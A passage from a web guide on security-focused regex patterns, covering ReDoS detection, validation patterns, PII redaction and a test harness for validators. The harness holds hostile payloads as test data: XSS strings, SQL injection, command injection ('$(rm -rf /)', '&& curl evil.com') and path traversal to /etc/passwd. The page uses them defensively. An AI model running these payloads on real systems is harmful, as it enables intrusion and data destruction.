= logText.replace(\n      /\\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Z|a-z]{2,}\\b/g,\n      '[REDACTED-EMAIL]'\n    );\n    \n    return logText;\n  }\n}\u003c/code\u003e\u003c/pre\u003e\n\n\u003ch2 id=\"redos-prevention\"\u003eReDoS (Regex Denial of Service) Prevention\u003c/h2\u003e\n\n\u003ch3\u003eSafe Pattern Design\u003c/h3\u003e\n\u003cpre\u003e\u003ccode\u003eclass ReDoSPrevention {\n  // Identify potentially dangerous patterns\n  static identifyDangerousPatterns(pattern) {\n    const dangerousPatterns = [\n      // Nested quantifiers\n      /\\([^)]*\\+[^)]*\\)\\+/,\n      /\\([^)]*\\*[^)]*\\)\\*/,\n      \n      // Alternation with overlap\n      /\\([^)]*\\|[^)]*\\)\\*/,\n      /\\([^)]*\\|[^)]*\\)\\+/,\n      \n      // Catastrophic backtracking patterns\n      /\\([^)]*\\+[^)]*\\)\\*/,\n      /\\(.*\\)\\*/,\n      /\\(.*\\)\\+/\n    ];\n    \n    const foundIssues = [];\n    \n    dangerousPatterns.forEach((dangerousPattern, index) =\u003e {\n      if (dangerousPattern.test(pattern)) {\n        foundIssues.push({\n          type: 'potential_redos',\n          pattern: dangerousPattern.toString(),\n          severity: 'high'\n        });\n      }\n    });\n    \n    return foundIssues;\n  }\n  \n  // Convert dangerous patterns to safe alternatives\n  static makeSafePattern(pattern) {\n    // Replace nested quantifiers with possessive or atomic groups\n    let safePattern = pattern;\n    \n    // Convert (x+)+ to (?\u003ex+)+ where supported, or use alternatives\n    safePattern = safePattern.replace(/\\(([^)]+)\\+\\)\\+/g, '(?:$1)+');\n    safePattern = safePattern.replace(/\\(([^)]+)\\*\\)\\*/g, '(?:$1)*');\n    \n    // Convert alternation with quantifiers\n    safePattern = safePattern.replace(/\\(([^|]+)\\|([^)]+)\\)\\*/g, '(?:(?:$1)|(?:$2))*');\n    \n    return safePattern;\n  }\n  \n  // Test pattern for ReDoS vulnerability\n  static testForReDoS(pattern, timeout = 1000) {\n    const testInputs = [\n      'a'.repeat(50) + 'X',\n      'a'.repeat(100) + 'X',\n      'aaa'.repeat(20) + 'X',\n      'ab'.repeat(25) + 'X'\n    ];\n    \n    const results = [];\n    \n    testInputs.forEach(input =\u003e {\n      const start = Date.now();\n      \n      try {\n        const regex = new RegExp(pattern);\n        const result = regex.test(input);\n        const duration = Date.now() - start;\n        \n        results.push({\n          input: input.length \u003e 20 ? input.substring(0, 20) + '...' : input,\n          duration,\n          result,\n          suspicious: duration \u003e timeout\n        });\n        \n      } catch (error) {\n        results.push({\n          input: input.length \u003e 20 ? input.substring(0, 20) + '...' : input,\n          error: error.message,\n          suspicious: true\n        });\n      }\n    });\n    \n    return results;\n  }\n}\u003c/code\u003e\u003c/pre\u003e\n\n\u003ch2 id=\"secure-pattern-library\"\u003eSecure Pattern Library\u003c/h2\u003e\n\n\u003ch3\u003eProduction-Ready Secure Patterns\u003c/h3\u003e\n\u003cpre\u003e\u003ccode\u003econst SecurePatterns = {\n  // User input patterns\n  username: /^[a-zA-Z0-9._-]{3,30}$/,\n  email: /^[a-zA-Z0-9.!#$%\u0026'*+\\/=?^_`{|}~-]+@[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?(?:\\.[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?)*$/,\n  phoneUS: /^\\+?1?[-\\s]?\\(?[2-9]\\d{2}\\)?[-\\s]?\\d{3}[-\\s]?\\d{4}$/,\n  \n  // Secure identifiers\n  uuid: /^[0-9a-f]{8}-[0-9a-f]{4}-[1-5][0-9a-f]{3}-[89ab][0-9a-f]{3}-[0-9a-f]{12}$/i,\n  apiKey: /^[a-zA-Z0-9]{32,128}$/,\n  sessionId: /^[a-zA-Z0-9+\\/=]{22,}$/,\n  \n  // Content security\n  safeHTML: /^[\\w\\s.,!?;:()\\[\\]{}\"'-]+$/,\n  filename: /^[a-zA-Z0-9._-]+\\.[a-zA-Z0-9]{1,10}$/,\n  urlPath: /^\\/(?:[a-zA-Z0-9._~!$\u0026'()*+,;=:@-]+\\/)*[a-zA-Z0-9._~!$\u0026'()*+,;=:@-]*$/,\n  \n  // Financial patterns\n  creditCard: {\n    visa: /^4[0-9]{12}(?:[0-9]{3})?$/,\n    mastercard: /^5[1-5][0-9]{14}$/,\n    amex: /^3[47][0-9]{13}$/,\n    discover: /^6(?:011|5[0-9]{2})[0-9]{12}$/\n  },\n  \n  // Network security\n  ipv4: /^(?:(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\\.){3}(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/,\n  ipv6: /^(?:[0-9a-fA-F]{1,4}:){7}[0-9a-fA-F]{1,4}$/,\n  macAddress: /^([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})$/,\n  \n  // Date and time (ISO 8601)\n  isoDateTime: /^\\d{4}-\\d{2}-\\d{2}T\\d{2}:\\d{2}:\\d{2}(?:\\.\\d{3})?(?:Z|[+-]\\d{2}:\\d{2})$/,\n  isoDate: /^\\d{4}-\\d{2}-\\d{2}$/,\n  \n  // Security headers\n  cspDirective: /^[a-z-]+\\s+[\\w\\s'\":.\\/-]+$/i,\n  bearerToken: /^Bearer\\s+[A-Za-z0-9\\-._~+\\/]+=*$/\n};\n\n// Validation functions using secure patterns\nclass SecureValidation {\n  static validate(type, input) {\n    const pattern = SecurePatterns[type];\n    \n    if (!pattern) {\n      throw new Error(`Unknown validation type: ${type}`);\n    }\n    \n    const isValid = pattern.test(input);\n    \n    return {\n      valid: isValid,\n      input: input,\n      type: type,\n      sanitized: isValid ? input.trim() : null\n    };\n  }\n  \n  static validateMultiple(validations) {\n    const results = {};\n    let allValid = true;\n    \n    for (const [key, {type, value}] of Object.entries(validations)) {\n      const result = this.validate(type, value);\n      results[key] = result;\n      \n      if (!result.valid) {\n        allValid = false;\n      }\n    }\n    \n    return {\n      allValid,\n      results\n    };\n  }\n}\u003c/code\u003e\u003c/pre\u003e\n\n\u003ch2 id=\"security-testing\"\u003eSecurity Testing and Validation\u003c/h2\u003e\n\n\u003ch3\u003eAutomated Security Testing\u003c/h3\u003e\n\u003cpre\u003e\u003ccode\u003eclass SecurityTester {\n  constructor() {\n    this.testPayloads = {\n      xss: [\n        '\u003cscript\u003ealert(1)\u003c/script\u003e',\n        'javascript:alert(1)',\n        'on error=alert(1)',\n        '\u003cimg src=x onerror=alert(1)\u003e',\n        'data:text/html,\u003cscript\u003ealert(1)\u003c/script\u003e'\n      ],\n      \n      sqlInjection: [\n        \"'; DROP TABLE users; --\",\n        \"' OR '1'='1\",\n        'UNION SELECT * FROM admin',\n        '1; UPDATE users SET password = \"hacked\"',\n        \"'; EXEC xp_cmdshell('dir'); --\"\n      ],\n      \n      commandInjection: [\n        '; cat /etc/passwd',\n        '| whoami',\n        '$(rm -rf /)',\n        '`id`',\n        '\u0026\u0026 curl evil.com'\n      ],\n      \n      pathTraversal: [\n        '../../../etc/passwd',\n        '..\\\\..\\\\..\\\\windows\\\\system32\\\\drivers\\\\etc\\\\hosts',\n        '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd',\n        '....//....//....//etc//passwd'\n      ],\n      \n      redos: [\n        'a'.repeat(50) + 'X',\n        'ab'.repeat(25) + 'X',\n        '((a+)+)+X',\n        '(a|a)*X'\n      ]\n    };\n  }\n  \n  // Test validation function against attack payloads\n  testValidationFunction(validationFn, type = 'all') {\n    const results = {\n      passed: 0,\n      failed: 0,\n      errors: 0,\n      details: []\n    };\n    \n    const payloadsToTest = type === 'all' ? \n      Object.values(this.testPayloads).flat() : \n      this.testPayloads[type] || [];\n    \n    payloadsToTest.forEach(payload =\u003e {\n      try {\n        const result = validationFn(payload);\n        \n        // Security validation should reject malicious payloads\n        if (result === false || \n            (typeof result === 'object' \u0026\u0026 result.valid === false)) {\n          results.passed++;\n          results.details.push({\n            payload: payload.substring(0, 50) + '...',\n            result: 'BLOCKED',\n            status: 'PASS'\n          });\n        } else {\n          results.failed++;\n          results.details.push({\n            payload: payload.substring(0, 50) + '...',\n            result: 'ALLOWED',\n            status: 'FAIL - SECURITY VULNERABILITY'\n          });\n        }\n      } catch (error) {\n        results.errors++;\n        results.details.push({\n          payload: payload.substring(0, 50) + '...',\n          result: `ERROR: ${error.message}`,\n          status: 'ERROR'\n        });\n      }\n    });\n    \n    return results;\n  }\n  \n  // Performance test for ReDoS\n  testReDoSVulnerability(pattern, timeout = 1000) {\n    const testInputs = this.testPayloads.redos;\n    const results = [];\n    \n    testInputs.forEach(input =\u003e {\n      const start = performance.now();\n      \n      try {\n        const regex = new RegExp(pattern);\n        \n        // Set timeout for test\n        const timeoutId = setTimeout(() =\u003e {\n          throw new Error('Timeout - possible ReDoS vulnerability');\n        }, timeout);\n        \n        const result = regex.test(input);\n        clearTimeout(timeoutId);\n        \n        const duration = performance.now() - start;\n        \n        results.push({\n          input: input.substring(0, 30) + '...',\n          duration: Math.round(duration),\n          result,\n          vulnerable: duration \u003e (timeout * 0.8)\n        });\n        \n      } catch (error) {\n        results.push({\n          input: input.substring(0, 30) + '...',\n          duration: '\u003etimeout',\n          error: error.message,\n          vulnerable: true\n        });\n      }\n    });\n    \n    return results;\n  }\n  \n  // Generate security test report\n  generateSecurityReport(validationFunctions) {\n    const report = {\n      timestamp: new Date().toISOString(),\n      summary: {\n        totalTests: 0,\n        passed: 0,\n        failed: 0,\n        errors: 0\n      },\n      functions: {}\n    };\n    \n    for (const [name, fn] of Object.entries(validationFunctions)) {\n      const testResult = this.testValidationFunction(fn);\n      report.functions[name] = testResult;\n      \n      report.summary.totalTests += \n        testResult.passed + testResult.failed + testResult.errors;\n      report.summary.passed += testResult.passed;\n      report.summary.failed += testResult.failed;\n      report.summary.errors += testResult.errors;\n    }\n    \n    report.summary.passRate = \n      (report.summary.passed / report.summary.totalTests * 100).toFixed(2);\n    \n    return report;\n  }\n}\n\n// Usage example\nconst tester = new SecurityTester();\n\n// Test email validation function\nconst emailValidator = (email) =\u003e {\n  return /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\\.[a-zA-Z]{2,}$/.test(email);\n};\n\nconst securityResults = tester.testValidationFunction(emailValidator, 'xss');\nconsole.log('Security test results:', securityResults);\u003c/code\u003e\u003c/pre\u003e\n\n\u003ch2 id=\"compliance-patterns\"\u003eCompliance and Privacy Patterns\u003c/h2\u003e\n\n\u003ch3\u003eData Privacy Patterns\u003c/h3\u003e\n\u003cpre\u003e\u003ccode\u003eclass PrivacyCompliance {\n  // Detect PII (Personally Identifiable Information)\n  static detectPII(text) {\n    const piiPatterns = {\n      ssn: /\\b\\d{3}-\\d{2}-\\d{4}\\b|\\b\\d{9}\\b/g,\n      creditCard: /\\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12})\\b/g,\n      phone: /\\b\\(?\\d{3}\\)?[-\\s.]?\\d{3}[-\\s.]?\\d{4}\\b/g,\n      email: /\\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Z|a-z]{2,}\\b/g,\n      ipAddress: /\\b(?:\\d{1,3}\\.){3}\\d{1,3}\\b/g,\n      passport: /\\b[A-Z]{1,2}\\d{6,9}\\b/g\n    };\n    \n    const findings = {};\n    \n    for (const [type, pattern] of Object.entries(piiPatterns)) {\n      const matches = text.match(pattern) || [];\n      if (matches.length \u003e 0) {\n        findings[type] = matches;\n      }\n    }\n    \n    return findings;\n  }\n  \n  // GDPR compliance - validate data processing consent\n  static validateGDPRConsent(consentData) {\n    const requiredFields = {\n      timestamp: /^\\d{4}-\\d{2}-\\d{2}T\\d{2}:\\d{2}:\\d{2}(?:\\.\\d{3})?Z$/,\n      userId: /^[a-zA-Z0-9_-]{1,50}$/,\n      consentType: /^(marketing|analytics|functional|necessary)$/,\n      ipAddress: /^(?:(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\\.){3}(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/,\n      userAgent: /^.{1,500}$/\n    };\n    \n    const validation = {};\n    \n    for (const [field, pattern] of Object.entries(requiredFields)) {\n      const value = consentData[field];\n      validation[field] = {\n        present: !!value,\n        valid: value ? pattern.test(value) : false\n      };\n    }\n    \n    const allValid = Object.values(validation)\n      .every(v =\u003e v.present \u0026\u0026 v.valid);\n    \n    return {\n      valid: allValid,\n      fields: validation\n    };\n  }\n  \n  // Data anonymization patterns\n  static anonymizeData(text) {\n    const anonymizationRules = {\n      email: {\n        pattern: /\\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Z|a-z]{2,}\\b/g,\n        replacement: '[EMAIL-REDACTED]'\n      },\n      phone: {\n        pattern: /\\b\\(?\\d{3}\\)?[-\\s.]?\\d{3}[-\\s.]?\\d{4}\\b/g,\n        replacement: '[PHONE-REDACTED]'\n      },\n      ssn: {\n        pattern: /\\b\\d{3}-\\d{2}-\\d{4}\\b/g,\n        replacement: '[SSN-REDACTED]'\n      },\n      creditCard: {\n        pattern: /\\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12})\\b/g,\n        replacement: '[CARD-REDACTED]'\n      },\n      ipAddress: {\n        pattern: /\\b(?:\\d{1,3}\\.){3}\\d{1,3}\\b/g,\n        replacement: '[IP-REDACTED]'\n      }\n    };\n    \n    let anonymized = text;\n    \n    for (const [type, rule] of Object.entries(anonymizationRules)) {\n      anonymized = anonymized.replace(rule.pattern, rule.replacement);\n    }\n    \n    return anonymized;\n  }\n}\u003c/code\u003e\u003c/pre\u003e\n\n\u003ch2\u003eConclusion\u003c/h2\u003e\n\n\u003cp\u003eSecurity-focused regex patterns are essential for modern web applications. Key principles to remember:\u003c/p\u003e\n\n\u003cul\u003e\n\u003cli\u003e\u003cstrong\u003eDefense in Depth:\u003c/strong\u003e Use regex as part of a comprehensive security strategy\u003c/li\u003e\n\u003cli\u003e\u003cstrong\u003eWhitelist Approach:\u003c/strong\u003e Define what's allowed rather than what's forbidden\u003c/li\u003e\n\u003cli\u003e\u003cstrong\u003eInput Sanitization:\u003c/strong\u003e Always sanitize data before and after regex validation\u003c/li\u003e\n\u003cli\u003e\u003cstrong\u003ePerformance Security:\u003c/strong\u003e Prevent ReDoS attacks through careful pattern design\u003c/li\u003e\n\u003cli\u003e\u003cstrong\u003eRegular Testing:\u003c/strong\u003e Continuously test patterns against known attack vectors\u003c/li\u003e\n\u003cli\u003e\u003cstrong\u003eCompliance:\u003c/strong\u003e Ensure patterns meet regulatory requirements for data protection\u003c/li\u003e\n\u003c/ul\u003e\n\n\u003cp\u003eRemember that regex alone cannot guarantee security. Always combine regex validation with other security measures including parameterized queries, output encoding, CSRF tokens, and proper authentication mechanisms.\u003c/p\u003e\n\n\u003cp\u003eStay updated with the latest security threats and adjust your regex patterns accordingly. Regular security audits and penetration testing should include validation of your regex patterns and their effectiveness against current attack vectors.\u003c/p\u003e"])</script><script>self.__next_f.push([1,"6:[\"$\",\"$L13\",null,{\"guide\":{\"title\":\"Security-Focused Regex Patterns: Preventing Attacks and Data Breaches\",\"description\":\"Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications.\",\"content\":\"$14\",\"relatedPatterns\":[\"csrf-protection-token\",\"secure-password-check\",\"api-key-validation\",\"email-validation-javascript\"]}}]\n"])</script><script>self.__next_f.push([1,"10:[[\"$\",\"meta\",\"0\",{\"name\":\"viewport\",\"content\":\"width=device-width, initial-scale=1\"}],[\"$\",\"meta\",\"1\",{\"charSet\":\"utf-8\"}],[\"$\",\"title\",\"2\",{\"children\":\"Security-Focused Regex Patterns: Preventing Attacks and Data Breaches - Regex Guide | RegexLibrary | RegexLibrary\"}],[\"$\",\"meta\",\"3\",{\"name\":\"description\",\"content\":\"Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications.\"}],[\"$\",\"meta\",\"4\",{\"name\":\"author\",\"content\":\"DevTools Network\"}],[\"$\",\"link\",\"5\",{\"rel\":\"manifest\",\"href\":\"/site.webmanifest\",\"crossOrigin\":\"use-credentials\"}],[\"$\",\"meta\",\"6\",{\"name\":\"keywords\",\"content\":\"regex,regular expressions,patterns,validation,javascript,python,php,email validation,phone number,url validation,date format,credit card,security\"}],[\"$\",\"meta\",\"7\",{\"name\":\"creator\",\"content\":\"DevTools Network\"}],[\"$\",\"meta\",\"8\",{\"name\":\"publisher\",\"content\":\"DevTools Network\"}],[\"$\",\"meta\",\"9\",{\"name\":\"robots\",\"content\":\"index, follow\"}],[\"$\",\"meta\",\"10\",{\"name\":\"googlebot\",\"content\":\"index, follow, max-video-preview:-1, max-image-preview:large, max-snippet:-1\"}],[\"$\",\"link\",\"11\",{\"rel\":\"canonical\",\"href\":\"https://regexlibrary.io/guides/security-regex-patterns/\"}],[\"$\",\"meta\",\"12\",{\"property\":\"og:title\",\"content\":\"Security-Focused Regex Patterns: Preventing Attacks and Data Breaches - Regex Guide | RegexLibrary\"}],[\"$\",\"meta\",\"13\",{\"property\":\"og:description\",\"content\":\"Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications.\"}],[\"$\",\"meta\",\"14\",{\"property\":\"og:url\",\"content\":\"https://regexlibrary.io/guides/security-regex-patterns/\"}],[\"$\",\"meta\",\"15\",{\"property\":\"og:site_name\",\"content\":\"RegexLibrary\"}],[\"$\",\"meta\",\"16\",{\"property\":\"og:type\",\"content\":\"article\"}],[\"$\",\"meta\",\"17\",{\"name\":\"twitter:card\",\"content\":\"summary_large_image\"}],[\"$\",\"meta\",\"18\",{\"name\":\"twitter:site\",\"content\":\"@regexlibrary\"}],[\"$\",\"meta\",\"19\",{\"name\":\"twitter:creator\",\"content\":\"@regexlibrary\"}],[\"$\",\"meta\",\"20\",{\"name\":\"twitter:title\",\"content\":\"RegexLibrary - 10,000+ Production-Ready Regex Patterns\"}],[\"$\",\"meta\",\"21\",{\"name\":\"twitter:description\",\"content\":\"Battle-tested regex patterns with test cases and examples. Used by 47k+ developers.\"}],[\"$\",\"meta\",\"22\",{\"name\":\"twitter:image\",\"content\":\"https://regexlibrary.io/twitter-image.png\"}],[\"$\",\"link\",\"23\",{\"rel\":\"icon\",\"href\":\"/favicon-16x16.png\",\"sizes\":\"16x16\",\"type\":\"image/png\"}],[\"$\",\"link\",\"24\",{\"rel\":\"icon\",\"href\":\"/favicon-32x32.png\",\"sizes\":\"32x32\",\"type\":\"image/png\"}],[\"$\",\"link\",\"25\",{\"rel\":\"icon\",\"href\":\"/favicon.ico\"}],[\"$\",\"link\",\"26\",{\"rel\":\"apple-touch-icon\",\"href\":\"/apple-touch-icon.png\",\"sizes\":\"180x180\",\"type\":\"image/png\"}],[\"$\",\"link\",\"27\",{\"rel\":\"icon\",\"href\":\"/android-chrome-192x192.png\",\"sizes\":\"192x192\",\"type\":\"image/png\"}],[\"$\",\"link\",\"28\",{\"rel\":\"icon\",\"href\":\"/android-chrome-512x512.png\",\"sizes\":\"512x512\",\"type\":\"image/png\"}],[\"$\",\"meta\",\"29\",{\"name\":\"next-size-adjust\"}]]\n"])</script><script>self.__next_f.push([1,"5:null\n"])</script></body></html>
